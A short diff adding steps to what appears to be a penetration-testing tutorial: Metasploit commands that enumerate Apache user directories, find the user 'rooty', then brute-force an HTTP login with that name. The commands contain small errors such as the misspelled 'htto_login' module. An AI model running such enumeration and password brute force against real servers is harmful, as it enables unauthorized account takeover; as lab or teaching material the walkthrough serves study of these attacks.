@@ -56,6 +56,14 @@ msf>use auxiliary/scanner/http/apache_userdir_enum
 msf>info
 msf>set USER_FILE /usr/share/metasploit-framework/data/wordlists/common_users.txt
 msf>run
+Terminal output: Users found: rooty
+Now we can use the previous username that we got, and go on with perform brute force in regards to get the password.
+msf>search http_login
+msf>use auxiliary/scanner/http/htto_login
+We need to specify the username that we want to use
+msf>echo "rooty" > user.txt
+msf>set USER_FILE /root/user.txt
+msf>run
 
 
 How does Directory Listing in essencially works
